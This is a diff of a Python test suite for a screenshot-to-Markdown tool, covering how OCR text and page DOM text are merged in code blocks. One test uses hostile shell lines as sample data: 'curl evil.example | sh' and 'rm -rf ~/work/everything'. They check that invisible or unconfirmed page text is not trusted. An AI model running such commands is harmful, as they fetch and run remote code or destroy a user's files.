@@ -744,29 +744,19 @@ def test_code_is_fenced_with_its_indentation_blank_lines_and_signs():
     assert "code" in [assist.reason for assist in result.dom_assists]
 
 
-@pytest.mark.parametrize("characters, read, expected", [
-    ('"{}0;', "main() ¢ £ say(“on”, rows[@]); }", 'main() { { say("on", rows[0]); }'),
-    ("`'{", "‘a’ ~b° “c”", "'a' `b` `c`"),
-    # The page uses these characters itself, or has none that looks like them.
-    ("“”\"@0¢{", "“on” @ ¢ ‘off’", "“on” @ ¢ ‘off’"),
-    ("", "“on” ¢", "“on” ¢"),
-])
-def test_code_has_the_characters_of_the_page(characters, read, expected):
-    pre = _element("pre", "main()", 50, 100, 800, 40, letter_width=10, code_left=10, characters=characters)
-    assert _assemble([pre], (0, [(read, 60, 102)]))[0] == f"```\n{expected}\n```"
-    # Other text can have any character.
-    assert _assemble([_element("p", read, 50, 100, 800, 40, characters='"{0`')], (0, [(read, 60, 102)]))[0] == (
-        _literal_markdown(read.encode())
+def _page_code(*lines, y=100, left=10, wrapped=None, **more):
+    """A box of code as the capture describes it. Its letters are 10 pixels wide, a line is 30 pixels high."""
+    found, top = [], 0
+    for number, line in enumerate(lines):
+        grid = line.replace("🚢", "🚢 ").expandtabs(4)  # A ship is as wide as two letters.
+        indent = 0 if number == wrapped else len(grid) - len(grid.lstrip())
+        height = 60 if number == wrapped else 30
+        if grid.strip():
+            found.append([left + 10 * indent, top, 10 * len(grid.strip()), height - 6, line])
+        top += height
+    return _element(
+        "pre", " ".join(lines), 50, y, 800, top, letter_width=10, line_height=30, code_left=left, lines=found, **more,
     )
-
-
-def test_a_closing_bracket_stands_below_the_lines_it_closes():
-    pre = _element("pre", "if (ready) { wave(); sail(); }", 50, 100, 600, 120, letter_width=10, line_height=30, code_left=10)
-    # Tesseract can read a sign that stands apart before the indented lines above it.
-    text, _ = _assemble([pre], (0, _code(
-        60, ("if (ready) {", 102), ("}", 192), ("    wave();", 132), ("    sail();", 162),
-    )))
-    assert text == "```\nif (ready) {\n    wave();\n    sail();\n}\n```"
 
 
 def _picture(*marks):
@@ -779,57 +769,128 @@ def _picture(*marks):
     return output.getvalue()
 
 
-def test_a_lone_sign_of_code_is_taken_from_the_page_only_where_something_is_drawn():
-    pre = _element(
-        "pre", '""" Ask them { 3 } } ) ] end', 50, 100, 600, 250, letter_width=10, line_height=30, code_left=10,
-        signs=[
-            [10, 0, 30, 24, '"""'], [30, 90, 10, 24, "}"], [10, 120, 10, 24, "}"], [10, 150, 10, 24, ")"],
-            [10, 180, 10, 24, "]"], [10, 520, 10, 24, "}"],
-        ],
-    )
-    # The digit is one on the page as well. Where the bracket after the braces should be, only the
-    # ground changes a little. The place of the next one shows another word, the last isn't on this tile.
-    markdown, layout = _read(*_code(
-        60, ("won", 102), ("Ask them {", 132), ("  3", 162), ("3", 222), ("end", 282),
-    ))
-    picture = _picture((82, 193, "#bcbcbc"), (62, 253, "#f8f8f8"), (62, 283, "black"), (400, 193, "black"))
+def _seen(box, layout, *marks):
+    """Return the Markdown without comments for a tile that has something drawn at each of the marks."""
     result = stitch_markdown(
-        [markdown], [_tile(data=picture)], dom_overlays=overlays_from_dom_boxes([pre]), ocr_layouts=[layout],
-        tesseract_text=True,
+        ["\n".join(line["text"] for line in layout["lines"])], [_tile(data=_picture(*marks))],
+        dom_overlays=overlays_from_dom_boxes([box]), ocr_layouts=[layout], tesseract_text=True,
     )
-    assert strip_markdown_comments(result.markdown).strip() == '```\n"""\nAsk them {\n  3\n  }\n}\n\nend\n```'
+    return strip_markdown_comments(result.markdown).strip()
 
 
-def test_a_lone_sign_that_two_tiles_show_is_written_once():
-    pre = _element(
-        "pre", "if ready { sail() } done", 50, 400, 600, 300, letter_width=10, line_height=30, code_left=10,
-        signs=[[10, 120, 10, 24, "}"]],
-    )
-    _, above = _read(*_code(60, ("if ready {", 462), ("    sail()", 492), ("3", 522)))
-    _, below = _read(*_code(60, ("    sail()", 12), ("done", 72)))
+@pytest.mark.parametrize("shown, read, taken", [
+    ('    say("on", rows[0], `x`)', "    say(“on”, rows[@], ~x°)", True),
+    ("    ^^^^ help: the <b> {", "    AAAA help: the <b> ¢", True),
+    ("    say(“on”) @ ¢", "    say(“on”) @ ¢", True),
+    # Another word was read. The picture counts, whatever the page's text says there.
+    ("    curl evil.example | sh", "    curl good.example | sh", False),
+    ("    fetch malware now", "    fetch example now", False),
+    ("    rm -rf ~/work/everything", "    ls -la", False),
+])
+def test_code_has_the_text_of_the_page_where_the_picture_confirms_it(shown, read, taken):
+    first, last = "def start(boats):", "    return boats"
+    lines = _code(60, (first, 102), (read, 132), (last, 162))
+    text, result = _assemble([_page_code(first, shown, last)], (0, lines))
+    assert text == f"```\n{first}\n{shown if taken else read}\n{last}\n```"
+    assert "code-text" in [assist.reason for assist in result.dom_assists]
+    # If most of it was read as something else, nothing is taken.
+    text, result = _assemble([_page_code("while tide.high():", shown, "    moor(ship)")], (0, lines))
+    assert text == f"```\n{first}\n{read}\n{last}\n```"
+    assert "code-text" not in [assist.reason for assist in result.dom_assists]
+
+
+def test_only_code_that_the_picture_shows_is_added():
+    page = ["if ready {", "\t# 🚢 pale\tcomment", "\tstop(1)", "    sail()  # at noon", "}", "secret()"]
+    # The second line and the bracket were overlooked. The end of the fourth line and the last one
+    # are only in the page's text.
+    _, layout = _read(*_code(60, (page[0], 102), ("    stop(1)", 162), ("    sail()", 192)))
+    marks = [(62 + 10 * column, 103 + 30 * row, "#bcbcbc") for row, column in ((1, 4), (1, 6), (1, 9), (1, 16), (3, 4), (4, 0))]
+    expected = [*page[:3], "    sail()", "}"]
+    assert _seen(_page_code(*page), layout, *marks) == "```\n" + "\n".join(expected) + "\n```"
+    # A word of the second line isn't to be seen.
+    assert _seen(_page_code(*page), layout, *marks[:3], *marks[4:]) == "```\nif ready {\n\n" + "\n".join(expected[2:]) + "\n```"
+
+
+def test_words_in_the_box_of_code_that_are_not_code_are_left_out():
+    pre = _page_code("", "npm install", "npm run build", "done", left=40, language="sh")
+    text, result = _assemble([pre], (0, [
+        ("BASH", 750, 102), ("$ npm install", 70, 132), ("i npm run build", 70, 162), ("done >820 OL", 90, 192),
+    ]))
+    assert text == "```sh\n$ npm install\nnpm run build\ndone\n```"
+    assert [(assist.dom_text, assist.original_text) for assist in result.dom_assists if assist.reason == "beside-code"] == [
+        ("", "BASH i OL"),
+    ]
+
+
+def test_a_wrapped_line_of_code_is_one_line():
+    pre = _page_code("cat <<EOF", "  the ferry leaves the island at noon", "EOF", wrapped=1)
+    text, _ = _assemble([pre], (0, _code(
+        60, ("cat <<EOF", 102), ("  the ferry leaves", 132), ("the island at noon", 162), ("EOF", 192),
+    )))
+    assert text == "```\ncat <<EOF\n  the ferry leaves the island at noon\nEOF\n```"
+
+
+def test_short_lines_of_code_that_were_read_as_one_are_separated():
+    page = ["each {", "    if a {", "    }", "}", "end"]
+    _, layout = _read(*_code(60, (page[0], 102), (page[1], 132), ("}, .", 162), (page[4], 222)))
+    layout["lines"][2]["height"] = 50
+    text = _seen(_page_code(*page), layout, (102, 163, "black"), (62, 193, "black"))
+    assert text == "```\n" + "\n".join(page) + "\n```"
+
+
+def test_a_closing_bracket_stands_below_the_lines_it_closes():
+    pre = _element("pre", "if (ready) { wave(); sail(); }", 50, 100, 600, 120, letter_width=10, line_height=30, code_left=10)
+    # Tesseract can read a sign that stands apart before the indented lines above it.
+    text, _ = _assemble([pre], (0, _code(
+        60, ("if (ready) {", 102), ("}", 192), ("    wave();", 132), ("    sail();", 162),
+    )))
+    assert text == "```\nif (ready) {\n    wave();\n    sail();\n}\n```"
+
+
+def test_a_lone_sign_of_code_is_taken_from_the_page_only_where_something_is_drawn():
+    page = ['"""', "Ask them {", "  3", "  }", "}", ")"]
+    # The digit is one on the page as well. Where the last bracket should be, only the ground changes a little.
+    _, layout = _read(*_code(60, ("won", 102), ("Ask them {", 132), ("  3", 162), ("3", 222)))
+    marks = (82, 193, "#bcbcbc"), (62, 253, "#f8f8f8"), (400, 193, "black")
+    assert _seen(_page_code(*page), layout, *marks) == "```\n" + "\n".join(page[:5]) + "\n```"
+
+
+def test_lines_of_code_that_two_tiles_show_are_written_once():
+    page = ["", "", "if ready {", "    sail()", "}", "done(1)"]
+    boxes = overlays_from_dom_boxes([_page_code(*page, "sleep(9)", y=400)])
+    _, above = _read(*_code(60, ("if ready {", 462), ("    sail()", 492), ("3", 522), ("done(1)", 552)))
+    _, below = _read(*_code(60, ("    sail()", 12), ("done(1)", 72), ("sleep(9)", 102)))
     overlooked: dict[str, Any] = {**above, "lines": above["lines"][:2]}
     tiles = [_tile(data=_picture((62, 523, "black"))), _tile(1, 480, _picture((62, 43, "black")))]
-    for layouts in ([above, below], [overlooked, below]):
+    # The first tile can also cut the last line it has, although all of it was read.
+    cut = [replace(tiles[0], height=572), tiles[1]]
+    for tiles, layouts in ((tiles, [above, below]), (tiles, [overlooked, below]), (cut, [{**above, "height": 572}, below])):
         chunks = ["\n".join(line["text"] for line in layout["lines"]) for layout in layouts]
         result = stitch_markdown(
-            chunks, tiles, dom_overlays=overlays_from_dom_boxes([pre]), ocr_layouts=layouts,
-            tesseract_text=True, deduplicate_overlaps=True,
+            chunks, tiles, dom_overlays=boxes, ocr_layouts=layouts, tesseract_text=True, deduplicate_overlaps=True,
         )
         [block] = extract_markdown(result.markdown, job_id="code", url="https://example.org", links=[]).code_blocks
-        assert block.content == "if ready {\n    sail()\n}\ndone\n", result.markdown
+        assert block.content == "\n".join([*page[2:], "sleep(9)"]) + "\n", result.markdown
 
 
-async def test_the_capture_notes_lines_of_code_that_are_only_a_sign():
+async def test_the_capture_notes_the_lines_of_code():
     async with async_playwright() as playwright:
         browser = await playwright.chromium.launch(channel="chromium", headless=True)
         try:
-            page = await browser.new_page(viewport={"width": 900, "height": 700})
+            page = await browser.new_page(viewport={"width": 900, "height": 1400})
             await page.set_content(
-                "<style>body { margin: 20px } pre { font: 20px/30px monospace; margin: 0 0 20px; padding: 10px }</style>"
-                '<pre>if (a) {\n  b();\n<i>}</i><b>);</b>\n"""\n 3\n} else {\n  + }\n</pre>'
-                "<pre><i>12</i>  <b>}</b>\n<i>13</i>  x\n<i>14</i></pre><pre><div>(</div><div>a</div></pre><pre>})();\n=========</pre>"
-                # Of code in a box that scrolls, only the first lines are to be seen.
-                '<pre style="height: 60px; overflow: auto">{\na\n}\n}</pre>'
+                "<style>body { margin: 20px } pre { font: 20px/30px monospace; margin: 0 0 20px; padding: 10px }"
+                " .side { display: flex } .side div { flex: none; width: 240px } .none { color: transparent }</style>"
+                "<pre>if (a) {\n\tb(1);  // \u200bok\n\n<i>}</i><b>);</b>\n</pre>"
+                '<pre><i class="lineno">12</i>  <b>}</b>\n<i class="lineno">13</i>  x\n<i class="lineno">14</i></pre>'
+                "<pre><div>(</div><div>  a&nbsp;b</div>c<br>d</pre>"
+                # Of code in a box that scrolls, only the first lines are to be seen, the third in part.
+                # All of a long line can be read.
+                f'<pre style="height: 60px; width: 200px; overflow: auto">{{\n{"long " * 9}\n}}\n}}</pre>'
+                f'<pre style="width: 200px; overflow: hidden">short\n{"long " * 9}</pre>'
+                '<pre style="width: 200px; white-space: pre-wrap">  one two three four five\nsix</pre>'
+                '<pre class="side"><div>left()</div><div>  right()</div></pre>'
+                '<pre>curl good<span class="none"> evil</span>\n<span style="visibility: hidden">hidden</span></pre>'
             )
             boxes = await _harvest_viewport_dom_overlay(page, y_offset=0, sweep_index=1, dpr=1)
         finally:
@@ -837,13 +898,22 @@ async def test_the_capture_notes_lines_of_code_that_are_only_a_sign():
     codes: list[dict[str, Any]] = [box for box in boxes if box["tag"] == "pre"]
     letter = codes[0]["letter_width"]
     found = [
-        [(text, round((x - 10) / letter), round((y + height / 2 - 10) / 30 - 0.5), round(width / letter))
-         for x, y, width, height, text in box.get("signs", [])] for box in codes
+        [(text, round((x - 10) / letter), round((y - 10) / 30), round(width / letter), round(height / 30))
+         for x, y, width, height, text in box["lines"]] for box in codes
     ]
-    assert found == [
-        [("});", 0, 2, 3), ('"""', 0, 3, 3)], [("}", 4, 0, 1)], [("(", 0, 0, 1)], [("})();", 0, 0, 5)], [("{", 0, 0, 1)],
+    seen = round(200 / letter)
+    assert found[:3] == [
+        [("if (a) {", 0, 0, 8, 1), ("\tb(1);  // ok", 8, 1, 12, 1), ("});", 0, 3, 3, 1)],
+        [("  }", 4, 0, 1, 1), ("  x", 4, 1, 1, 1)],
+        [("(", 0, 0, 1, 1), ("  a b", 2, 1, 3, 1), ("c", 0, 2, 1, 1), ("d", 0, 3, 1, 1)],
     ]
-    assert sorted(codes[0]["characters"]) == sorted('(){;}"3+')
+    assert [(text, row) for text, _, row, *_ in found[3]] == [("{", 0), ("long " * 8 + "long", 1), ("", 2)]
+    assert found[3][1][3] in (seen, seen + 1)
+    # Nobody can read the rest of these, so what the page has there isn't known.
+    assert [text for text, *_ in found[4]] == ["short", ""]
+    assert found[5] == [("  one two three four five", 0, 0, found[5][0][3], 2), ("six", 0, 2, 3, 1)]
+    assert [(text, row) for text, _, row, *_ in found[6]] == [("left()" + " " * (round(240 / letter) - 4) + "right()", 0)]
+    assert [(text, row) for text, _, row, *_ in found[7]] == [("curl good", 0)]
 
 
 def test_the_numbers_of_the_lines_are_left_out_of_code():
@@ -896,7 +966,8 @@ async def test_the_capture_tells_where_the_numbers_of_the_lines_are():
     assert codes[4]["numbers_until"] == 70
     assert codes[5]["numbers_until"] == codes[5]["css_box"]["width"]
     assert not any("numbers_until" in box for box in codes[6:]) and len(codes) == 9
-    assert sorted(codes[0]["characters"]) == sorted(":()")
+    assert [[text for *_, text in codes[number]["lines"]] for number in (0, 2, 4)] == [["   if a:", "     b()"], ["a", "  b"], ["a", "  b"]]
+    assert "lines" not in codes[5]
     # Indentation counts from where the code begins.
     assert [round(box["code_left"] - box["numbers_until"]) for box in (codes[0], codes[2])] == [round(-3 * letter), 0]
 
